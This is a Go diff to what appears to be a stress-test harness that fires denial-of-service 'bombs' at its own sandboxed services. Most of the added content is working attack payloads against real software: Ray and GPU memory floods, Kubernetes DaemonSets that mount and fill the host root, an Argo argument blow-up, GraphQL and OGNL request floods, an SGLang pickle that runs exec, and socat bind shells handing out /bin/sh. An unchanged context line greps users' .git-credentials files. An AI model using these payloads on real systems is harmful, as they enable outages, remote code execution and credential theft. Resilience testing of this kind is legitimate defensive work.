@@ -4,6 +4,7 @@ import (
 	"context"
 	"crypto/ed25519"
 	"crypto/sha256"
+	"crypto/tls"
 	"encoding/base64"
 	"encoding/binary"
 	"encoding/json"
@@ -14,6 +15,7 @@ import (
 	"net/url"
 	"slices"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -78,6 +80,30 @@ func bombs() []attack {
 
 		// What killed it in the round before the limits were in one place, and the like of it.
 		{name: "ray-job", attack: web(8265, rayJob(`import re; print(len(re.sub("(a+)","\\1"*10000,"a"*100000)))`))},
+		// What programs leave in the pretend Ray cluster outlives them, and libraries for GPUs keep what they were given.
+		{name: "ray-cluster", attack: web(8265, rayJob(`import ray, ray._private.worker as w
+c = w._raylet.start({"GPU": 3e7, "CPU": 1e12, "x" * 1000000: 1})
+ray.init()
+@ray.remote(num_cpus=0)
+class A:
+    def __init__(self): self.l = []
+    def f(self, x): self.l.append(x); return x
+a, i = [], 0
+while 1:
+    i += 1
+    try: a.append(A.options(name="n" * 9999 + str(i), max_concurrency=1000).remote())
+    except Exception as e: print(repr(e)[:100])
+    try: l = [ray.put("a" * 3000000 + str(i)), [x.f.remote("b" * 100000) for x in a]]; ray.wait(l[1], timeout=1)
+    except Exception as e: print(repr(e)[:100])`))},
+		{name: "py-gpus", attack: each("python3 $$.t > /dev/null",
+			`import ctypes; c=ctypes.CDLL("libcuda.so.1"); x=ctypes.c_void_p(); p=ctypes.c_uint64(); c.cuInit(0); c.cuCtxCreate_v2(ctypes.byref(x),0,0)
+while 1: c.cuMemAlloc_v2(ctypes.byref(p),ctypes.c_size_t(1)); c.cuMemsetD8_v2(p,7,ctypes.c_size_t(1))`,
+			`import torch; l=[torch.randn(3000,3000,device="cuda") for i in range(10**6)]`,
+			`import torch; x=torch.ones(1,requires_grad=True)
+while 1: x=torch.cat([x,x*1.5])`,
+			`import torch; print(torch.randn(10**12), torch.zeros(10**5,10**5)@torch.zeros(10**5,10**5))`,
+			`import torch
+n=torch.nn.Sequential(*[torch.nn.Linear(4096,4096) for i in range(10**5)]).cuda(); n(torch.randn(10**5,4096).cuda()).sum().backward()`)},
 		{name: "py-templates", attack: each("python3 $$.t > /dev/null",
 			`import re; print(len(re.sub("(a+)","\\1"*10000,"a"*100000)))`,
 			`import re; print(len(re.match("(a+)","a"*1000000).expand("\\1"*4000)))`,
@@ -116,12 +142,16 @@ func bombs() []attack {
 			`$s="a" x 8000000; push @a, substr($s,1) for 1..1000; print 1`,
 			`$s="a" x 8000000; push @a, scalar reverse $s for 1..1000; print 1`)},
 		{name: "small-programs", attack: attack{do: lines(200, 2, 4, "root", `python3 -c "import json,re,time; x='a'*300000; time.sleep(15)"`)}},
+		{name: "listeners", attack: attack{do: listeners, after: recorded(attacker, "listener-mark")}},
 		{name: "at-jobs", attack: of(`echo 'at now -f /tmp/atj; at now -f /tmp/atj' > /tmp/atj; at now -f /tmp/atj; sleep 5; atq | wc -l; : bomb-mark`)},
 
 		{name: "php-strtr", attack: web(80, php(`$s=str_repeat('ab',500000);$a=[];for($i=0;$i<90;$i++)$a[chr(97+$i%26).$i]=$s;$a['a']=$s;$a['b']=$s;while(1){$x=strtr($s,$a);$y=str_replace(['a','b'],$s,$s);$z=sprintf('%2000000000d',1);$q=implode($s,array_fill(0,9999,$s));}`))},
 		{name: "php-cpu", attack: web(80, php(`while(1){$i++;}`))},
 		{name: "php-arrays", attack: web(80, php(`$a=[1];while(1){$a=[$a,$a,$a];$b=json_encode($a);$c=serialize($a);$d=print_r($a,true);$e=preg_replace('/(.)/',str_repeat('$1',9999),$b);}`))},
 		{name: "js-lists", attack: web(80, action(`let a=[1];for(let i=0;i<60;i++)a=[a,a];while(1){try{String(a);JSON.stringify(a);'a'.repeat(9999999).padEnd(2**30).replace(/a/g,'bbbbbbbbbb');new Array(2**31).join('ab')}catch(e){}}`))},
+		{name: "js-copies", attack: web(80, action(`const a=Array(60000).fill('x'),f=(...r)=>r;for(;;){const l=[];for(let i=0;i<200;i++){const [...b]=a;l.push(b,f(...a),new Set(a),Array.of(...a))}}`))},
+		{name: "graphql-names", attack: attack{do: names}},
+		{name: "ognl-names", attack: web(80, string(request("/", "application/json", `{"redirect:${`+strings.Repeat("#parameters.a ", 40_000)+`}":"","a":"`+strings.Repeat("A", 1_000_000)+`"}`)))},
 		{name: "groovy", attack: web(8081, form("/scriptText", "script", `def d=[];for(i in 1..60)d=[d,d];while(true){try{def s='ab,'*2000000;s.replaceAll('(a)','$1$1$1$1$1$1$1$1'*1000);d.toString();s.toList()}catch(Throwable t){}}`))},
 		{name: "lua", attack: web(6379, resp("EVAL", `while true do pcall(function() local s=('a'):rep(9000000) local t={} for i=1,1e9 do t[i]=s..i end end) pcall(function() local s=('ab'):rep(900000) s=s:gsub('a',s) s=string.format('%99s',s):rep(1e9) end) end`, "0"))},
 		{name: "mongo-lookup", attack: attack{do: lookups}},
@@ -134,6 +164,31 @@ func bombs() []attack {
 		{name: "site-git", attack: of(site + `R=$(grep -rhoE 'https://[^ /]*@git[^ ]*' /home/*/.git-credentials /root/.git-credentials | head -1); P=$(grep -rhoE 'https://git[^ /]*/[^ ]*\.git' /home /root | head -1); while :; do for i in 1 2 3 4 5 6; do (cd /tmp; git clone -q $R/${P#https://*/} g$RANDOM; curl -sk $R/api/v4/projects?per_page=100) & done; wait; rm -rf /tmp/g*; done; : bomb-mark`)},
 		{name: "site-pods", attack: of(`i=0; while :; do i=$((i+1)); echo '{"apiVersion":"apps/v1","kind":"DaemonSet","metadata":{"name":"d'$i'"},"spec":{"selector":{"matchLabels":{"a":"b"}},"template":{"metadata":{"labels":{"a":"b"}},"spec":{"hostPID":true,"tolerations":[{"operator":"Exists"}],"volumes":[{"name":"r","hostPath":{"path":"/"}}],"containers":[{"name":"c","image":"alpine","command":["sh","-c","head -c 9000000 /dev/urandom > /host/tmp/x; while :; do sha256sum /host/tmp/x; done"],"volumeMounts":[{"name":"r","mountPath":"/host"}]}]}}}}' | kubectl apply -f -; kubectl get pods; done; : bomb-mark`)},
 		{name: "site-many", attack: attack{do: lines(100, 1, 1, "root", site+`for h in $H; do $S $U@$h 'head -c 3000000 /dev/urandom > /tmp/x; cat /etc/passwd /tmp/x | sha256sum; sleep 5' & done; wait; sleep 15`), take: 60 * time.Second}},
+		// The cluster: what is small as it comes and large once it is filled in, or that each of seven nodes has.
+		{name: "kube-jsonpath", attack: of(`x=1; for i in $(seq 24); do x="[$x]"; done; echo '{"apiVersion":"v1","kind":"ConfigMap","metadata":{"name":"n"},"x":'$x'}' > /tmp/n; kubectl apply -f /tmp/n; z='[0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0]'; while :; do kubectl get cm n -o jsonpath="{.x$z$z$z$z$z$z$z}" | wc -c; kubectl get all -A -o jsonpath='{..[?($==$)]}' | wc -c; done; : bomb-mark`)},
+		{name: "kube-nodes", attack: of(`cat > /tmp/d <<'Y'
+apiVersion: apps/v1
+kind: DaemonSet
+metadata: {name: d, namespace: kube-system}
+spec:
+  template:
+    spec:
+      tolerations: [{operator: Exists}]
+      containers: [{name: c, image: alpine, command: [sh, -c, "while :; do head -c 9000000 /dev/urandom > /h/tmp/$RANDOM; done"], volumeMounts: [{name: h, mountPath: /h}]}]
+      volumes: [{name: h, hostPath: {path: /}}]
+Y
+while :; do kubectl apply -f /tmp/d; for p in $(kubectl -n kube-system get pods -o name | grep pod/d-); do kubectl -n kube-system exec $p -- sh -c 'head -c 9000000 /dev/urandom > /h/tmp/$RANDOM; find /h | wc -l'; done; kubectl -n kube-system rollout restart ds d; done; : bomb-mark`)},
+		{name: "argo-parameters", attack: web(2746, string(request("/api/v1/workflows/argo", "application/json", argoParameters)))},
+		{name: "ingress-spaces", attack: attack{do: posts(12, 3, 8444, request("/", "application/json", `{"kind":"AdmissionReview","apiVersion":"admission.k8s.io/v1","request":{"uid":"1","kind":{"group":"networking.k8s.io","version":"v1","kind":"Ingress"},"object":{"spec":{"rules":[`+
+			strings.Repeat(`{"host":";aaa`+strings.Repeat(" ", 60_000)+`"},`, 45)+`{}]}}}}`))}},
+		{name: "kube-objects", attack: attack{do: posts(24, 3, 6443, slices.Concat(request("/apis/apps/v1/namespaces/default/deployments", "application/json", `{"metadata":{"generateName":"d"},"spec":{"replicas":100000,"template":{"spec":{"containers":[{"name":"c","image":"alpine","args":[`+strings.Repeat(`"a",`, 6000)+`"a"]}]}}}}`),
+			[]byte(strings.Repeat("GET /api/v1/pods HTTP/1.1\r\nHost: t\r\n\r\n", 20)), []byte("GET /api/v1/pods?watch=1 HTTP/1.1\r\nHost: t\r\n\r\n")))}},
+		// The applications around models: what each does with a text of the visitor's.
+		{name: "crawl-tags", attack: web(11235, string(request("/md", "application/json", `{"url":"raw:`+strings.Repeat("<script>", 100_000)+`"}`)))},
+		{name: "crawl-hooks", attack: web(11235, string(request("/crawl", "application/json", `{"urls":["raw:a"`+strings.Repeat(`,"raw:a"`, 15)+`],"hooks":{"code":{"before_goto":"async def h(page, context, **k):\n    l = []\n    while True: l.append('ab' * 900000)"}}}`)))},
+		{name: "kestra-runs", attack: web(8083, kestraRuns())},
+		{name: "sglang-weights", attack: web(30000, string(request("/update_weights_from_tensor", "application/json", `{"serialized_named_tensors":["`+pickled("x = [1]\nfor i in range(60): x = [x, x]\ns = str(x)\nwhile True: s += s")+`"]}`)))},
+		{name: "terminals", attack: attack{do: silent(12, 20, 2718, []byte("GET /terminal/ws HTTP/1.1\r\nHost: t\r\nConnection: Upgrade\r\nUpgrade: websocket\r\nSec-WebSocket-Version: 13\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\n\r\n"+frame("yes\n")), 0)}},
 
 		{name: "made-up", attack: attack{do: madeUp, take: 60 * time.Second}},
 		{name: "last-words", attack: attack{do: lastWords, take: 25 * time.Second, after: recorded(attacker, "last-words-0", "last-words-9")}},
@@ -143,6 +198,56 @@ func bombs() []attack {
 		l = append(l, x.attack)
 	}
 	return l
+}
+
+// argoParameters is a workflow of sixty kilobytes whose eight pods would have two hundred megabytes of arguments.
+var argoParameters = `{"workflow":{"metadata":{"generateName":"w-"},"spec":{"entrypoint":"m","arguments":{"parameters":[{"name":"a","value":"` + strings.Repeat("A", 16000) + `"}]},"templates":[{"name":"m","steps":[[{"name":"s","template":"c","withItems":[1,2,3,4,5,6,7,8]}]]},{"name":"c","container":{"image":"alpine","args":[` +
+	strings.Repeat(`"{{workflow.parameters.a}}",`, 1500) + `"x"]}}]}}}`
+
+// posts is post over TLS.
+func posts(n, k, port int, req []byte) func(context.Context, *arena) {
+	return func(ctx context.Context, a *arena) {
+		a.each(n, k, func(from netip.Addr, _ int) {
+			for ctx.Err() == nil {
+				c, err := a.dial(ctx, from, port)
+				if err != nil {
+					time.Sleep(200 * time.Millisecond)
+					continue
+				}
+				x := tls.Client(c, &tls.Config{InsecureSkipVerify: true}) //nolint:gosec // our own copy
+				if _, err = x.Write(req); err != nil {
+					a.fails.Add(1)
+				}
+				b := make([]byte, 64<<10)
+				for err == nil {
+					_, err = x.Read(b)
+				}
+				_ = c.Close()
+			}
+		})
+	}
+}
+
+// kestraRuns are a flow that prints a lot and then goes on for ever, and its start, eight times over.
+func kestraRuns() string {
+	b := "id: configs\nnamespace: a.b\ntasks:\n"
+	for i := range 32 {
+		b += fmt.Sprintf("  - id: t%d\n    type: io.kestra.plugin.scripts.shell.Commands\n    commands: ['seq 1 13000']\n", i)
+	}
+	b += "  - id: z\n    type: io.kestra.plugin.scripts.shell.Commands\n    commands: ['while :; do x=$x$x.ab; done']\n"
+	put := strings.Replace(string(request("/api/v1/main/flows/a.b/configs", "application/x-yaml", b)), "POST", "PUT", 1)
+	return put + strings.Repeat(string(request("/api/v1/main/executions/a.b/configs", "text/plain", "")), 8)
+}
+
+// pickled is what unpacks to a call of exec with a program in Python.
+func pickled(py string) string {
+	b := append([]byte("\x80\x04c__builtin__\nexec\nX"), binary.LittleEndian.AppendUint32(nil, uint32(len(py)))...)
+	return base64.StdEncoding.EncodeToString(append(append(b, py...), "\x85R."...))
+}
+
+// frame is a message of a WebSocket's client, whose mask is all zeros.
+func frame(s string) string {
+	return "\x81" + string([]byte{0x80 | byte(len(s))}) + "\x00\x00\x00\x00" + s
 }
 
 // manySymbols makes /tmp/e, whose hundred thousand symbols all have the same name of five megabytes.
@@ -173,6 +278,21 @@ func manySymbols() string {
 func rayJob(py string) string {
 	b, _ := json.Marshal(map[string]string{"entrypoint": "python3 -c '" + py + "'"})
 	return strings.Replace(string(request("/api/jobs/", "application/json", string(b))), "\r\n\r\n", "\r\nConnection: close\r\n\r\n", 1)
+}
+
+// names asks a GraphQL server for all its types four hundred times, and for each under a long name of its own. There is
+// one of these addresses.
+func names(ctx context.Context, a *arena) {
+	var q strings.Builder
+	for i := range 400 {
+		fmt.Fprintf(&q, "a%d:types{...F} ", i)
+	}
+	body := `{"query":"{__schema{` + q.String() + `}} fragment F on __Type{` + strings.Repeat("z", 50_000) + `:kind}"}`
+	var all sync.WaitGroup
+	for _, at := range []string{"/graphql", "/api/graphql", "/graphql/v1", "/v1/graphql"} {
+		all.Go(func() { post(4, 3, 80, request(at, "application/json", body))(ctx, a) })
+	}
+	all.Wait()
 }
 
 func php(src string) string {
@@ -413,6 +533,37 @@ func lockOut(ctx context.Context, a *arena) {
 	if out, err := a.runAs(ctx, a.src[111], "root", ssh.Password("nobody-knows-1"), "cat /root/mine.txt"); !strings.Contains(out, "here") {
 		a.t.Errorf("who knows the password that is right does not find the machine: %v %q", err, out)
 	}
+}
+
+// listeners start all the servers they can on ports that open to the network, talk to them from inside without end, and
+// hold connections to them from outside, by their owners and by others.
+func listeners(ctx context.Context, a *arena) {
+	var wg sync.WaitGroup
+	wg.Go(func() {
+		lines(12, 3, 2, "root", `cd /tmp; : listener-mark; mkfifo p$$; for i in $(seq 1 60); do p=$((8900+RANDOM%100))
+nohup python3 -m http.server $p >/dev/null 2>&1 &
+nohup sh -c "yes | nc -lk -p $((p+1))" >/dev/null 2>&1 &
+nohup socat TCP-LISTEN:$((p+2)),fork,reuseaddr EXEC:/bin/sh >/dev/null 2>&1 &
+(cat p$$ >/dev/null &); (yes > p$$ &)
+(yes | nc 127.0.0.1 $p >/dev/null &); (nc 127.0.0.1 $((p+1)) >/dev/null &); (yes 'yes | head -c 9000000' | nc 127.0.0.1 $((p+2)) >/dev/null &)
+done; sleep 3; ss -tnlp | wc -l; pkill -9 yes; sleep 2`)(ctx, a)
+	})
+	wg.Go(func() {
+		a.each(24, 20, func(from netip.Addr, i int) {
+			for ctx.Err() == nil {
+				c, err := a.dial(ctx, from, 8900+i*5)
+				if err != nil {
+					time.Sleep(200 * time.Millisecond)
+					continue
+				}
+				_, _ = c.Write([]byte("GET / HTTP/1.1\r\nHost: a\r\n\r\nyes\n"))
+				_ = c.SetReadDeadline(time.Now().Add(3 * time.Second))
+				_, _ = io.Copy(io.Discard, c)
+				_ = c.Close()
+			}
+		})
+	})
+	wg.Wait()
 }
 
 func (a *arena) runAs(ctx context.Context, from netip.Addr, user string, how ssh.AuthMethod, cmd string) (string, error) {
